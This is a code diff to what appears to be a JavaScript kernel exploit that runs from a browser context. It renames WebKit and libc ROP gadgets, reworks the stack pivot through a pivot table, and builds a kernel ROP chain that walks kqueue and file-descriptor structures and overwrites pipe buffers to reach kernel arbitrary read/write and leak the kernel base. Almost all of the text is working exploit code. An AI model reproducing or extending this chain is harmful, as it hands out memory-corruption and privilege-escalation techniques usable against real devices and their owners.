@@ -28,18 +28,20 @@ function init() {
   make_karw_pipe();
 
   // read gadgets to init pte so that kernel context can use it
-  arw.view(impl.wk_LEAVE_RET).getBInt(0, true);
-  arw.view(impl.lc_getcontext).getBInt(0, true);
-  arw.view(impl.wk_POP_RAX_RET).getBInt(0, true);
-  arw.view(impl.wk_POP_RBX_RET).getBInt(0, true);
-  arw.view(impl.wk_POP_RSI_RET).getBInt(0, true);
-  arw.view(impl.wk_POP_RDI_RET).getBInt(0, true);
-  arw.view(impl.wk_ADD_RAX_RDI_RET).getBInt(0, true);
-  arw.view(impl.wk_MOV_RSP_RDI_RET).getBInt(0, true);
-  arw.view(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET).getBInt(0, true);
-  arw.view(impl.wk_MOV_QWORD_PTR_RDI_RAX_RET).getBInt(0, true);
-  arw.view(impl.wk_MOV_QWORD_PTR_RDI_RSI_RET).getBInt(0, true);
-  arw.view(impl.wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX).getBInt(0, true);
+  arw.view(webkit_gadgets.RET).getBInt(0, true);
+  arw.view(webkit_gadgets.LEAVE_RET).getBInt(0, true);
+  arw.view(libc_gadgets.getcontext).getBInt(0, true);
+  arw.view(webkit_gadgets.POP_RCX_RET).getBInt(0, true);
+  arw.view(webkit_gadgets.POP_RAX_RET).getBInt(0, true);
+  arw.view(webkit_gadgets.POP_RBX_RET).getBInt(0, true);
+  arw.view(webkit_gadgets.POP_RSI_RET).getBInt(0, true);
+  arw.view(webkit_gadgets.POP_RDI_RET).getBInt(0, true);
+  arw.view(webkit_gadgets.ADD_RAX_RCX_RET).getBInt(0, true);
+  arw.view(libc_gadgets.MOV_RSP_PTR_RDI_38_POP_RDI_RET).getBInt(0, true);
+  arw.view(webkit_gadgets.MOV_RAX_QWORD_PTR_RDI_RET).getBInt(0, true);
+  arw.view(webkit_gadgets.MOV_QWORD_PTR_RDI_RAX_RET).getBInt(0, true);
+  arw.view(webkit_gadgets.MOV_QWORD_PTR_RDI_RSI_RET).getBInt(0, true);
+  arw.view(webkit_gadgets.PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX).getBInt(0, true);
 
   logger.info('Environment init completed !!');
 }
@@ -68,74 +70,76 @@ function build_krop(stack, frame) {
 
   const insts = [];
 
-  insts.push(impl.wk_POP_RDI_RET);
+  insts.push(0)
+
+  insts.push(webkit_gadgets.POP_RDI_RET);
   frame.valueof(insts, 'context');
-  insts.push(impl.lc_getcontext);
+  insts.push(libc_gadgets.getcontext);
 
   frame.load(insts, 'context');
 
-  insts.push(impl.wk_POP_RDI_RET);
+  insts.push(webkit_gadgets.POP_RCX_RET);
   insts.push(8);
-  insts.push(impl.wk_ADD_RAX_RDI_RET);
+  insts.push(webkit_gadgets.ADD_RAX_RCX_RET);
 
   frame.store(insts, 'rbx_addr');
 
-  frame.pop(insts, impl.wk_POP_RDI_RET, 'rbx_addr');
-  insts.push(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET);
+  frame.pop(insts, webkit_gadgets.POP_RDI_RET, 'rbx_addr');
+  insts.push(webkit_gadgets.MOV_RAX_QWORD_PTR_RDI_RET);
 
   frame.store(insts, 'kq');
 
-  insts.push(impl.wk_POP_RDI_RET);
+  insts.push(webkit_gadgets.POP_RCX_RET);
   insts.push(0x98);
-  insts.push(impl.wk_ADD_RAX_RDI_RET);
+  insts.push(webkit_gadgets.ADD_RAX_RCX_RET);
 
   frame.store(insts, 'kq_fdp_addr');
 
-  frame.pop(insts, impl.wk_POP_RDI_RET, 'kq_fdp_addr');
-  insts.push(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET);
+  frame.pop(insts, webkit_gadgets.POP_RDI_RET, 'kq_fdp_addr');
+  insts.push(webkit_gadgets.MOV_RAX_QWORD_PTR_RDI_RET);
 
   frame.store(insts, 'kq_fdp');
 
-  frame.pop(insts, impl.wk_POP_RDI_RET, 'kq_fdp');
-  insts.push(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET);
+  frame.pop(insts, webkit_gadgets.POP_RDI_RET, 'kq_fdp');
+  insts.push(webkit_gadgets.MOV_RAX_QWORD_PTR_RDI_RET);
 
   frame.store(insts, 'fdt_ofiles');
 
   for (const { fd, name } of targets) {
     frame.load(insts, 'fdt_ofiles');
-    insts.push(impl.wk_POP_RDI_RET);
+    insts.push(webkit_gadgets.POP_RCX_RET);
     insts.push(fd * k_filedesc_sizeof);
-    insts.push(impl.wk_ADD_RAX_RDI_RET);
+    insts.push(webkit_gadgets.ADD_RAX_RCX_RET);
 
     frame.store(insts, `${name}_file_addr`);
 
-    frame.pop(insts, impl.wk_POP_RDI_RET, `${name}_file_addr`);
-    insts.push(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET);
+    frame.pop(insts, webkit_gadgets.POP_RDI_RET, `${name}_file_addr`);
+    insts.push(webkit_gadgets.MOV_RAX_QWORD_PTR_RDI_RET);
 
     frame.store(insts, `${name}_file`);
 
-    frame.pop(insts, impl.wk_POP_RDI_RET, `${name}_file`);
-    insts.push(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET);
+    frame.pop(insts, webkit_gadgets.POP_RDI_RET, `${name}_file`);
+    insts.push(webkit_gadgets.MOV_RAX_QWORD_PTR_RDI_RET);
 
     frame.store(insts, `${name}_f_data`);
   }
 
   frame.load(insts, 'master_pipe_f_data');
-  insts.push(impl.wk_POP_RDI_RET);
+  insts.push(webkit_gadgets.POP_RCX_RET);
   insts.push(0x10);
-  insts.push(impl.wk_ADD_RAX_RDI_RET);
+  insts.push(webkit_gadgets.ADD_RAX_RCX_RET);
 
   frame.store(insts, 'master_pipe_buffer_addr');
 
-  frame.pop(insts, impl.wk_POP_RSI_RET, 'victim_pipe_f_data');
-  frame.pop(insts, impl.wk_POP_RDI_RET, 'master_pipe_buffer_addr');
-  insts.push(impl.wk_MOV_QWORD_PTR_RDI_RSI_RET);
+  frame.pop(insts, webkit_gadgets.POP_RSI_RET, 'victim_pipe_f_data');
+  frame.pop(insts, webkit_gadgets.POP_RDI_RET, 'master_pipe_buffer_addr');
+  insts.push(webkit_gadgets.MOV_QWORD_PTR_RDI_RSI_RET);
 
-  frame.pop(insts, impl.wk_POP_RBX_RET, 'kq');
-  insts.push(impl.wk_POP_RAX_RET);
+  frame.pop(insts, webkit_gadgets.POP_RBX_RET, 'kq');
+  insts.push(webkit_gadgets.POP_RAX_RET);
   insts.push(0);
 
-  insts.push(impl.wk_LEAVE_RET);
+  insts.push(webkit_gadgets.LEAVE_RET);
 
   stack.prepare(insts, frame);
 }
@@ -176,14 +180,15 @@ function make_karw() {
   build_krop(stack, frame);
 
   const sp = stack.sp;
+  const pivot_table = mem.alloc(0x40);
+  arw.view(pivot_table).setBInt(0x38, sp, true);
 
   // used to overwrite apm_clone_data
   arw.view(msg_iov.addr).setBInt(0x18, dummy_acpi_sc, true);
-  arw.view(msg_iov.addr).setBInt(0x38, impl.wk_MOV_RSP_RDI_RET, true);
-  arw.view(msg_iov.addr).setBInt(0x40, impl.wk_RET, true);
-  arw.view(msg_iov.addr).setBInt(0x48, impl.wk_RET, true);
-  arw.view(msg_iov.addr).setBInt(0x50, impl.wk_RET, true);
-  arw.view(msg_iov.addr).setBInt(0x58, sp, true);
+  arw.view(msg_iov.addr).setBInt(0x38, libc_gadgets.MOV_RSP_PTR_RDI_38_POP_RDI_RET, true);
+  arw.view(msg_iov.addr).setBInt(0x58, pivot_table, true);
+
+  
 
   const kq_fd = fn.kqueue.invoke();
   if (kq_fd === -1) {
@@ -266,7 +271,7 @@ function make_karw() {
 
   logger.info('Achieved kernel ARW !!');
 
-  kernel_base = kview(kq).getBInt(0x60, true).sub(impl.k_kl_lock);
+  kernel_base = kview(kq).getBInt(0x60, true).sub(constants.k_kl_lock);
   logger.debug(`kernel_base: ${kernel_base}`);
 
   // addr of UAF malloc
